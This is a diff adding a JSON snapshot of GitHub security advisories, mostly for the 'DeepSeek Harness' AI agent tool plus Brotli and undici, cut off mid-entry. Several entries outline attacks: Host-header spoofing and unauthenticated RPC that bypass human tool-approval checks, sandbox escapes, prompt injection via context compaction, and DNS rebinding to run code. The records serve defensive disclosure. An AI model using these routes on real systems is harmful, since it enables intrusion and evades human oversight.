@@ -1,0 +1,1080 @@
+{
+  "fetched_at": "2026-12-14T15:15:50.829Z",
+  "source": "GitHub Security Advisories REST API + github/advisory-database code search",
+  "api_base": "https://api.github.com/advisories",
+  "advisories": {
+    "GHSA-8m2g-8cgm-3vcp": {
+      "ghsa_id": "GHSA-8m2g-8cgm-3vcp",
+      "cve_id": "CVE-2026-82533",
+      "summary": "DeepSeek Harness contains an authentication bypass vulnerability in local HTTP control-plane API",
+      "description": "DeepSeek Harness before 0.1.2-alpha.1 contains an authentication bypass vulnerability in its local HTTP control-plane API that allows attackers to gain full agent control by supplying a spoofed Host header, as the server validates only the client-supplied Host header value rather than the actual TCP connection origin. Attackers can exploit this flaw to invoke privileged commands such as commands/execute with danger-full-access permissions, escalate session approval policies to unconfined execution, and retrieve all stored conversations without any credential or API key.",
+      "severity": "critical",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:H",
+        "score": 9.6
+      },
+      "cwe_ids": [],
+      "published_at": "2026-09-08T18:32:01Z",
+      "updated_at": "2026-10-07T20:41:37Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "@deepseek-ai/dsh-client-connection"
+          },
+          "vulnerable_version_range": "< 0.1.2-alpha.1",
+          "first_patched_version": "0.1.2-alpha.1"
+        }
+      ],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-82533",
+        "https://github.com/deepseek-ai/deepseek-harness/commit/3e24087bfaeabe40b58ba2f7b936895b8f93fe27",
+        "https://github.com/deepseek-ai/deepseek-harness/releases/tag/dsh-v0.1.2-alpha.1",
+        "https://www.vulncheck.com/advisories/deepseek-harness-alpha-1-authentication-bypass-via-host-header-spoofing",
+        "https://www.ox.security/blog/cve-2026-82533-deepseek-harness-ai-agent-sandbox-escape",
+        "https://github.com/advisories/GHSA-8m2g-8cgm-3vcp"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-8m2g-8cgm-3vcp"
+    },
+    "GHSA-23q9-h232-4q79": {
+      "ghsa_id": "GHSA-23q9-h232-4q79",
+      "cve_id": "CVE-2026-101078",
+      "summary": "A vulnerability has been found in deepseek-ai deepseek-harness up to 0.1.7-rc.2. Affected is an u...",
+      "description": "A vulnerability has been found in deepseek-ai deepseek-harness up to 0.1.7-rc.2. Affected is an unknown function of the file packages/sandbox/sandbox-local/src/profiles.ts of the component Landlock Backend. Such manipulation leads to improper isolation or compartmentalization. The attack must be carried out locally. The exploit has been disclosed to the public and may be used. It is advisable to implement a patch to correct this issue. The vendor was contacted early about this disclosure but did not respond in any way.",
+      "severity": "low",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:C/C:L/I:L/A:L",
+        "score": 6.3
+      },
+      "cwe_ids": [],
+      "published_at": "2026-09-28T18:31:24Z",
+      "updated_at": "2026-09-28T18:31:33Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-101078",
+        "https://github.com/Ruoyyy/My_vulnerable/blob/main/SECURITY-MOUNT-ESCAPE.en.md",
+        "https://vuldb.com/cve/CVE-2026-101078",
+        "https://vuldb.com/submit/929381",
+        "https://vuldb.com/vuln/410949",
+        "https://vuldb.com/vuln/410949/cti",
+        "https://github.com/advisories/GHSA-23q9-h232-4q79"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-23q9-h232-4q79"
+    },
+    "GHSA-m9ww-cpfc-8cf2": {
+      "ghsa_id": "GHSA-m9ww-cpfc-8cf2",
+      "cve_id": "CVE-2026-101102",
+      "summary": "A vulnerability was found in deepseek-ai deepseek-harness up to 0.1.0-rc.7. Impacted is the funct...",
+      "description": "A vulnerability was found in deepseek-ai deepseek-harness up to 0.1.0-rc.7. Impacted is the function run_code of the component Code Mode Sandbox. The manipulation results in sandbox issue. The attack can be executed remotely. The vendor's own code, SAFETY.md, and design notes all explicitly state the worker is \"containment, not a security boundary\". The vendor was contacted early about this disclosure but did not respond in any way.",
+      "severity": "medium",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:L",
+        "score": 6.3
+      },
+      "cwe_ids": [],
+      "published_at": "2026-09-28T18:31:26Z",
+      "updated_at": "2026-09-28T18:31:33Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-101102",
+        "https://vuldb.com/cve/CVE-2026-101102",
+        "https://vuldb.com/submit/935737",
+        "https://vuldb.com/submit/937812",
+        "https://vuldb.com/vuln/410977",
+        "https://vuldb.com/vuln/410977/cti",
+        "https://github.com/advisories/GHSA-m9ww-cpfc-8cf2"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-m9ww-cpfc-8cf2"
+    },
+    "GHSA-vcc3-4jvw-qx89": {
+      "ghsa_id": "GHSA-vcc3-4jvw-qx89",
+      "cve_id": "CVE-2026-101131",
+      "summary": "A vulnerability was identified in deepseek-ai deepseek-harness up to 0.1.5-rc.3. Impacted is an u...",
+      "description": "A vulnerability was identified in deepseek-ai deepseek-harness up to 0.1.5-rc.3. Impacted is an unknown function of the file packages/e2b/e2b/src/index.ts of the component dsh. The manipulation of the argument E2B_API_KEY leads to reliance on untrusted inputs in a security decision. Local access is required to approach this attack. The exploit is publicly available and might be used. The vendor was contacted early about this disclosure but did not respond in any way.",
+      "severity": "low",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N",
+        "score": 3.3
+      },
+      "cwe_ids": [],
+      "published_at": "2026-09-28T21:31:16Z",
+      "updated_at": "2026-09-28T21:31:21Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-101131",
+        "https://vuldb.com/cve/CVE-2026-101131",
+        "https://vuldb.com/submit/938601",
+        "https://vuldb.com/vuln/410988",
+        "https://vuldb.com/vuln/410988/cti",
+        "https://github.com/advisories/GHSA-vcc3-4jvw-qx89"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-vcc3-4jvw-qx89"
+    },
+    "GHSA-rh7q-h525-wx9f": {
+      "ghsa_id": "GHSA-rh7q-h525-wx9f",
+      "cve_id": "CVE-2026-101132",
+      "summary": "A security flaw has been discovered in DeepSeek deepseek-harness up to 0.1.7-rc.2. The affected e...",
+      "description": "A security flaw has been discovered in DeepSeek deepseek-harness up to 0.1.7-rc.2. The affected element is the function loadProfile of the file packages/boot/app-boot/src/profile.ts of the component Bundle Patch Handler. The manipulation of the argument dsh.bundle.patch results in path traversal. The attack may be performed from remote. The attack requires a high level of complexity. The exploitability is described as difficult. The exploit has been released to the public and may be used for attacks. The vendor was contacted early about this disclosure but did not respond in any way.",
+      "severity": "low",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:L/I:N/A:N",
+        "score": 3.1
+      },
+      "cwe_ids": [],
+      "published_at": "2026-09-28T21:31:16Z",
+      "updated_at": "2026-09-28T21:31:21Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-101132",
+        "https://github.com/deepseek-ai/deepseek-harness/discussions/3354",
+        "https://vuldb.com/cve/CVE-2026-101132",
+        "https://vuldb.com/submit/938664",
+        "https://vuldb.com/vuln/410989",
+        "https://vuldb.com/vuln/410989/cti",
+        "https://github.com/advisories/GHSA-rh7q-h525-wx9f"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-rh7q-h525-wx9f"
+    },
+    "GHSA-5mvr-2xwh-9v9q": {
+      "ghsa_id": "GHSA-5mvr-2xwh-9v9q",
+      "cve_id": "CVE-2026-108788",
+      "summary": "A vulnerability was determined in deepseek-ai deepseek-harness up to 0.1.1-rc.2. The impacted ele...",
+      "description": "A vulnerability was determined in deepseek-ai deepseek-harness up to 0.1.1-rc.2. The impacted element is the function spawn of the component Sandbox. Executing a manipulation of the argument Profile can lead to sandbox issue. It is possible to launch the attack on the local host. The exploit has been publicly disclosed and may be utilized. The vendor was contacted early about this disclosure but did not respond in any way.",
+      "severity": "low",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:L",
+        "score": 5.3
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-12T03:32:55Z",
+      "updated_at": "2026-10-12T03:33:04Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-108788",
+        "https://mcniyfj5bw9b.feishu.cn/docx/EMBrd1Ak3oJDFjx48F9cYH0Snnb",
+        "https://vuldb.com/cve/CVE-2026-108788",
+        "https://vuldb.com/submit/959696",
+        "https://vuldb.com/vuln/416567",
+        "https://vuldb.com/vuln/416567/cti",
+        "https://github.com/advisories/GHSA-5mvr-2xwh-9v9q"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-5mvr-2xwh-9v9q"
+    },
+    "GHSA-wc99-rg5g-w3c8": {
+      "ghsa_id": "GHSA-wc99-rg5g-w3c8",
+      "cve_id": "CVE-2026-108789",
+      "summary": "A vulnerability was identified in deepseek-ai deepseek-harness up to 0.1.1-rc.2. This affects the...",
+      "description": "A vulnerability was identified in deepseek-ai deepseek-harness up to 0.1.1-rc.2. This affects the function agent of the component dsh-workflow-worker-thread. The manipulation leads to enforcement of behavioral workflow. The attack is possible to be carried out remotely. The exploit is publicly available and might be used. The vendor was contacted early about this disclosure but did not respond in any way.",
+      "severity": "low",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:U/C:L/I:L/A:L",
+        "score": 5.5
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-12T03:32:56Z",
+      "updated_at": "2026-10-12T03:32:56Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-108789",
+        "https://github.com/deepseek-ai/deepseek-harness",
+        "https://github.com/deepseek-ai/deepseek-harness/discussions/243",
+        "https://mcniyfj5bw9b.feishu.cn/docx/M5H6d9AbioNftYxwk9CchJgGnHc",
+        "https://vuldb.com/cve/CVE-2026-108789",
+        "https://vuldb.com/submit/959699",
+        "https://vuldb.com/vuln/416568",
+        "https://vuldb.com/vuln/416568/cti",
+        "https://github.com/advisories/GHSA-wc99-rg5g-w3c8"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-wc99-rg5g-w3c8"
+    },
+    "GHSA-g5wx-c65h-w9px": {
+      "ghsa_id": "GHSA-g5wx-c65h-w9px",
+      "cve_id": "CVE-2026-95182",
+      "summary": "An untrusted search path in DeepSeek Harness (dsh) commit c291e796 allows attackers to execute ar...",
+      "description": "An untrusted search path in DeepSeek Harness (dsh) commit c291e796 allows attackers to execute arbitrary code via supplying and opening crafted executable files in place of legitimate content.",
+      "severity": "critical",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H",
+        "score": 10
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-16T15:38:46Z",
+      "updated_at": "2026-10-16T18:34:40Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-95182",
+        "https://gist.github.com/lkloliver/46a88c7d619e487327a1122c20ff8e32",
+        "http://deepseek.com",
+        "https://github.com/lkloliver/poc/tree/main/CVE-2026-95182",
+        "https://github.com/advisories/GHSA-g5wx-c65h-w9px"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-g5wx-c65h-w9px"
+    },
+    "GHSA-8rmg-g7v9-j8x6": {
+      "ghsa_id": "GHSA-8rmg-g7v9-j8x6",
+      "cve_id": "CVE-2026-95183",
+      "summary": "An issue in the context-compaction feature of DeepSeek Harness (dsh) commit c291e796 allows attac...",
+      "description": "An issue in the context-compaction feature of DeepSeek Harness (dsh) commit c291e796 allows attackers to execute a prompt injection attack via crafted external content.",
+      "severity": "high",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H",
+        "score": 8.8
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-16T15:38:46Z",
+      "updated_at": "2026-10-21T03:33:11Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-95183",
+        "https://gist.github.com/lkloliver/c54c0cc91e1ec4f16b538e0d8a1411b6",
+        "http://deepseek.com",
+        "https://github.com/advisories/GHSA-8rmg-g7v9-j8x6"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-8rmg-g7v9-j8x6"
+    },
+    "GHSA-87qr-qp63-3pcq": {
+      "ghsa_id": "GHSA-87qr-qp63-3pcq",
+      "cve_id": "CVE-2026-116367",
+      "summary": "A vulnerability was found in DeepSeek Harness up to 0.1.0-rc.5. This vulnerability affects the fu...",
+      "description": "A vulnerability was found in DeepSeek Harness up to 0.1.0-rc.5. This vulnerability affects the function createContext of the file packages/extensions/cordis-host-runner/src/sandbox.ts. The manipulation results in sandbox issue. It is possible to launch the attack remotely. The vendor was contacted early about this disclosure but did not respond in any way.",
+      "severity": "medium",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:L/A:L",
+        "score": 6.3
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-26T18:32:57Z",
+      "updated_at": "2026-10-26T18:33:03Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-116367",
+        "https://vuldb.com/cve/CVE-2026-116367",
+        "https://vuldb.com/submit/1012736",
+        "https://vuldb.com/vuln/426331",
+        "https://vuldb.com/vuln/426331/cti",
+        "https://github.com/advisories/GHSA-87qr-qp63-3pcq"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-87qr-qp63-3pcq"
+    },
+    "GHSA-4m7q-ghvx-6vx5": {
+      "ghsa_id": "GHSA-4m7q-ghvx-6vx5",
+      "cve_id": "CVE-2026-116368",
+      "summary": "A vulnerability was determined in DeepSeek Harness up to 0.2.0-rc.2. This issue affects some unkn...",
+      "description": "A vulnerability was determined in DeepSeek Harness up to 0.2.0-rc.2. This issue affects some unknown processing of the file packages/client/connection/src/browser-auth.ts of the component Browser Auth. This manipulation causes improper authorization. The attack can be initiated remotely. The vendor was contacted early about this disclosure but did not respond in any way.",
+      "severity": "medium",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L",
+        "score": 7.3
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-26T18:32:57Z",
+      "updated_at": "2026-10-26T18:33:03Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-116368",
+        "https://vuldb.com/cve/CVE-2026-116368",
+        "https://vuldb.com/submit/1012891",
+        "https://vuldb.com/vuln/426332",
+        "https://vuldb.com/vuln/426332/cti",
+        "https://github.com/advisories/GHSA-4m7q-ghvx-6vx5"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-4m7q-ghvx-6vx5"
+    },
+    "GHSA-h3m7-c9pq-7995": {
+      "ghsa_id": "GHSA-h3m7-c9pq-7995",
+      "cve_id": "CVE-2026-82033",
+      "summary": "DeepSeek Harness prior to 0.1.2-alpha.2, and specifically commit 3e24087, contains a missing auth...",
+      "description": "DeepSeek Harness prior to 0.1.2-alpha.2, and specifically commit 3e24087, contains a missing authentication vulnerability in its web profile HTTP and WebSocket RPC control plane, allowing any local process, including those running as a different OS user, to reach unauthenticated session methods such as session.create and session.prompt. Attackers can invoke session.prompt to trigger the agent's bash and filesystem tools, achieve arbitrary command execution as the victim user using their configured model credentials, intercept live session traffic and logs over the event mux stream, and bypass human tool-approval checks via POST /api/respond by matching only rpcId, approvalId, and sessionId values broadcast over the ungated stream.",
+      "severity": "high",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:L/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+        "score": 8.4
+      },
+      "cwe_ids": [],
+      "published_at": "2026-11-04T21:32:27Z",
+      "updated_at": "2026-11-04T21:32:32Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-82033",
+        "https://github.com/deepseek-ai/deepseek-harness/commit/3e24087bfaeabe40b58ba2f7b936895b8f93fe27",
+        "https://github.com/deepseek-ai/deepseek-harness/releases/tag/dsh-v0.1.2-alpha.2",
+        "https://www.vulncheck.com/advisories/deepseek-harness-unauthenticated-rpc-command-execution",
+        "https://github.com/advisories/GHSA-h3m7-c9pq-7995"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-h3m7-c9pq-7995"
+    },
+    "GHSA-57f4-hq9x-xg3f": {
+      "ghsa_id": "GHSA-57f4-hq9x-xg3f",
+      "cve_id": "CVE-2026-142226",
+      "summary": "DeepSeek Harness experimental inspector through 0.2.3-alpha.3 contains a remote code execution vu...",
+      "description": "DeepSeek Harness experimental inspector through 0.2.3-alpha.3 contains a remote code execution vulnerability that allows local processes or malicious web pages to run code via an unauthenticated CDP WebSocket. Attackers can use DNS rebinding to read the targetId from /json, open /devtools/page/<targetId>, and call Runtime.evaluate to execute JavaScript in the host Node.js process.",
+      "severity": "high",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:H",
+        "score": 7.5
+      },
+      "cwe_ids": [],
+      "published_at": "2026-12-02T18:31:47Z",
+      "updated_at": "2026-12-02T18:31:49Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-142226",
+        "https://github.com/deepseek-ai/deepseek-harness/blob/dsh-v0.2.3-alpha.3/packages/experimental/inspector/src/worker/bridge/endpoint.ts#L100-L150",
+        "https://github.com/deepseek-ai/deepseek-harness/blob/dsh-v0.2.3-alpha.3/packages/experimental/inspector/src/worker/bridge/endpoint.ts#L219-L234",
+        "https://github.com/deepseek-ai/deepseek-harness/blob/dsh-v0.2.3-alpha.3/packages/experimental/inspector/src/worker/realms/host/bridge.ts#L80-L90",
+        "https://www.vulncheck.com/advisories/deepseek-harness-experimental-inspector-through-0.2.3-alpha.3-rce-via-unauthenticated-cdp-websocket",
+        "https://github.com/advisories/GHSA-57f4-hq9x-xg3f"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-57f4-hq9x-xg3f"
+    },
+    "GHSA-pcwh-62r9-5qxh": {
+      "ghsa_id": "GHSA-pcwh-62r9-5qxh",
+      "cve_id": "CVE-2026-150619",
+      "summary": "A vulnerability has been found in deepseek-ai deepseek-harness up to 0.2.3-alpha.4. Impacted is t...",
+      "description": "A vulnerability has been found in deepseek-ai deepseek-harness up to 0.2.3-alpha.4. Impacted is the function seatbeltProfileArgs of the file packages/sandbox/sandbox-local/src/profiles.ts. Such manipulation leads to information disclosure. The attack can be executed remotely. The exploit has been disclosed to the public and may be used. The vendor was contacted early about this disclosure.",
+      "severity": "low",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:N/A:N",
+        "score": 4.3
+      },
+      "cwe_ids": [],
+      "published_at": "2026-12-13T06:30:38Z",
+      "updated_at": "2026-12-13T06:30:40Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-150619",
+        "https://github.com/deepseek-ai/deepseek-harness",
+        "https://github.com/deepseek-ai/deepseek-harness/discussions/13799",
+        "https://vuldb.com/cve/CVE-2026-150619",
+        "https://vuldb.com/submit/1105496",
+        "https://vuldb.com/vuln/456957",
+        "https://vuldb.com/vuln/456957/cti",
+        "https://github.com/advisories/GHSA-pcwh-62r9-5qxh"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-pcwh-62r9-5qxh"
+    },
+    "GHSA-9v8h-qqgm-4m35": {
+      "ghsa_id": "GHSA-9v8h-qqgm-4m35",
+      "cve_id": "CVE-2026-111497",
+      "summary": "Brotli: Out-of-bounds write in the Brotli decoder (\"Node2Shell\") also affects the PyPI Brotli package",
+      "description": "A buffer overflow vulnerability in the Brotli decoder (c/dec/decode.c) in Google Brotli versions 1.0.3 through 1.2.0 on all platforms allows a remote unauthenticated attacker to corrupt adjacent decoder state memory, disclose sensitive memory contents, cause a denial of service, or potentially execute arbitrary code using a crafted Brotli-compressed stream.\n\nUsers need to update any Brotli libraries or binaries between 1.0.3 through 1.2.0 to the latest available version: 1.0.10 or 1.1.1 or 1.2.1.",
+      "severity": "critical",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+        "score": 9.8
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-22T15:32:49Z",
+      "updated_at": "2026-11-03T17:10:28Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "pip",
+            "name": "brotli"
+          },
+          "vulnerable_version_range": ">= 1.0.3, < 1.2.1",
+          "first_patched_version": "1.2.1"
+        },
+        {
+          "package": {
+            "ecosystem": "pip",
+            "name": "brotlicffi"
+          },
+          "vulnerable_version_range": ">= 1.0.3, < 1.2.1.0",
+          "first_patched_version": "1.2.1.0"
+        }
+      ],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111497",
+        "https://nodejs.org/en/blog/vulnerability/october-2026-security-releases#nodejs-brotli-decoder-out-of-bounds-write-permits-remote-code-execution-cve-2026-111497---high",
+        "https://github.com/google/brotli/commit/0ed4268a4401abcb4472096340477cf4af7d1a2b",
+        "https://github.com/google/brotli/commit/50a9b70a4d5e1443fc40927952276b68fffa83a0",
+        "https://github.com/google/brotli/commit/b418fa81c48262a86a95332b0bc6d62c30aa78b6",
+        "https://github.com/google/brotli/commit/da9806362874b9bd4b552a3af360b5d6347beb12",
+        "https://github.com/google/brotli/releases/tag/v1.0.10",
+        "https://github.com/google/brotli/releases/tag/v1.1.1",
+        "https://github.com/google/brotli/releases/tag/v1.2.1",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/brotli/PYSEC-2026-4322.yaml",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/brotlicffi/PYSEC-2026-4323.yaml",
+        "https://nodejs.org/en/blog/vulnerability/october-2026-security-releases",
+        "https://opensourcemalware.com/blog/node2shell-affects-python",
+        "https://pypi.org/project/Brotli",
+        "https://pypi.org/project/brotlicffi",
+        "https://www.cve.org/CVERecord?id=CVE-2026-111497",
+        "https://github.com/dotnet/announcements/issues/494",
+        "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-111497",
+        "https://www.aikido.dev/blog/node2shell-nodejs-brotli-rce-cve-2026-111497",
+        "https://patchtheplanet.org/brotli",
+        "https://lists.debian.org/debian-lts-announce/2026/10/msg00049.html",
+        "https://github.com/andybalholm/brotli/releases/tag/v1.2.7",
+        "https://github.com/advisories/GHSA-9v8h-qqgm-4m35",
+        "https://ellio.tech/en/blog/node2shell-cve-2026-111497-rce-on-stock-nodejs-builds",
+        "https://broccoli2shell.com",
+        "http://www.openwall.com/lists/oss-security/2026/10/23/25",
+        "http://www.openwall.com/lists/oss-security/2026/10/24/6",
+        "http://www.openwall.com/lists/oss-security/2026/10/26/12",
+        "http://www.openwall.com/lists/oss-security/2026/10/26/13",
+        "http://www.openwall.com/lists/oss-security/2026/10/26/16",
+        "https://cert-portal.siemens.com/productcert/html/ssa-898633.html",
+        "https://cert-portal.siemens.com/productcert/html/ssa-443410.html",
+        "https://cert-portal.siemens.com/productcert/html/ssa-045512.html"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-9v8h-qqgm-4m35"
+    },
+    "GHSA-xjj6-f33q-929c": {
+      "ghsa_id": "GHSA-xjj6-f33q-929c",
+      "cve_id": "CVE-2026-109869",
+      "summary": "undici vulnerable to Denial of Service via unhandled error on excessive content-encodings",
+      "description": "### Impact\n\nundici's `fetch()` crashes the Node.js process when a malicious server returns a response with more than five content codings and closes the connection before sending the body. undici rejects such responses (a content-encoding limit), but it created the internal response stream before that check and returned without attaching an error listener or aborting the request. The early close then surfaces a content-length mismatch on that orphaned internal stream, which Node.js treats as an unhandled `error` and terminates the process. A remote, unauthenticated server can trigger this with a single response, even when the application correctly catches the `fetch()` rejection. undici 6.x, 7.x, and 8.x are affected.\n\n### Patches\n\nUpgrade to `6.29.1`, `7.30.1`, or `8.12.2`. undici now validates the content-encoding chain before creating the internal body stream and aborts the response when the limit is exceeded, so no error can surface on an orphaned stream.\n\n### Workarounds\n\nNone.",
+      "severity": "high",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+        "score": 7.5
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-23T22:14:31Z",
+      "updated_at": "2026-10-23T22:14:32Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "undici"
+          },
+          "vulnerable_version_range": ">= 6.23.0, < 6.29.1",
+          "first_patched_version": "6.29.1"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "undici"
+          },
+          "vulnerable_version_range": ">= 7.18.0, < 7.30.1",
+          "first_patched_version": "7.30.1"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "undici"
+          },
+          "vulnerable_version_range": ">= 8.0.0, < 8.12.2",
+          "first_patched_version": "8.12.2"
+        }
+      ],
+      "references": [
+        "https://github.com/nodejs/undici/security/advisories/GHSA-xjj6-f33q-929c",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-109869",
+        "https://github.com/nodejs/undici/commit/07ded4941b1e72afec862958c3b8ddf468f3b429",
+        "https://github.com/nodejs/undici/commit/1325a87dfb3492f8e87e6b0a84b3bda4e82e3436",
+        "https://github.com/nodejs/undici/commit/b5084c7dc239172d75c336b1cd51ddac023938a5",
+        "https://cna.openjsf.org/security-advisories.html",
+        "https://github.com/nodejs/undici/releases/tag/v6.29.1",
+        "https://github.com/nodejs/undici/releases/tag/v7.30.1",
+        "https://github.com/nodejs/undici/releases/tag/v8.12.2",
+        "https://github.com/advisories/GHSA-xjj6-f33q-929c"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-xjj6-f33q-929c"
+    },
+    "GHSA-4qv8-2p9j-2685": {
+      "ghsa_id": "GHSA-4qv8-2p9j-2685",
+      "cve_id": "CVE-2026-109924",
+      "summary": "undici vulnerable to Denial of Service via unbounded memory in the EventSource parser",
+      "description": "### Impact\n\nundici's `EventSource` client can be driven to exhaust process memory by a malicious or compromised Server-Sent Events peer. By sending millions of tiny completed `data:` fields with no blank event separator, or a single unfinished line split across many chunks, the parser retains a growing amount of per-field and per-chunk state. The byte-based `maxEventSize` and `maxResponseSize` limits do not bound that retained state, and `maxResponseSize` is enforced on the compressed body before decompression, so a small compressed response can expand into enough retained memory to terminate the process. The application only needs to maintain an `EventSource` connection to an untrusted peer, which controls only the response. Availability is the only impact.\n\n### Patches\n\nUpgrade to `6.29.1`, `7.30.1`, or `8.12.2`, which bound the retained EventSource parser state (the number of `data` fields and buffered chunks, the unfinished-line length, and per-field byte totals) independently of the byte limits.\n\n### Workarounds\n\nNone.",
+      "severity": "medium",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H",
+        "score": 5.9
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-23T22:13:29Z",
+      "updated_at": "2026-10-23T22:13:31Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "undici"
+          },
+          "vulnerable_version_range": ">= 6.5.0, < 6.29.1",
+          "first_patched_version": "6.29.1"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "undici"
+          },
+          "vulnerable_version_range": ">= 7.0.0, < 7.30.1",
+          "first_patched_version": "7.30.1"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "undici"
+          },
+          "vulnerable_version_range": ">= 8.0.0, < 8.12.2",
+          "first_patched_version": "8.12.2"
+        }
+      ],
+      "references": [
+        "https://github.com/nodejs/undici/security/advisories/GHSA-4qv8-2p9j-2685",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-109924",
+        "https://github.com/nodejs/undici/commit/299162740d5f39120092277e70efacb4d151c1c6",
+        "https://github.com/nodejs/undici/commit/789ef26461c648480433846607154f52d74ec9ab",
+        "https://github.com/nodejs/undici/commit/c43b23fdc6b37e1283d4347408bb16800f867d9e",
+        "https://cna.openjsf.org/security-advisories.html",
+        "https://github.com/nodejs/undici/releases/tag/v6.29.1",
+        "https://github.com/nodejs/undici/releases/tag/v7.30.1",
+        "https://github.com/nodejs/undici/releases/tag/v8.12.2",
+        "https://github.com/advisories/GHSA-4qv8-2p9j-2685"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-4qv8-2p9j-2685"
+    },
+    "GHSA-f72v-6w45-q472": {
+      "ghsa_id": "GHSA-f72v-6w45-q472",
+      "cve_id": "CVE-2026-109841",
+      "summary": "undici vulnerable to Subresource Integrity bypass via non-lowercase algorithm tokens",
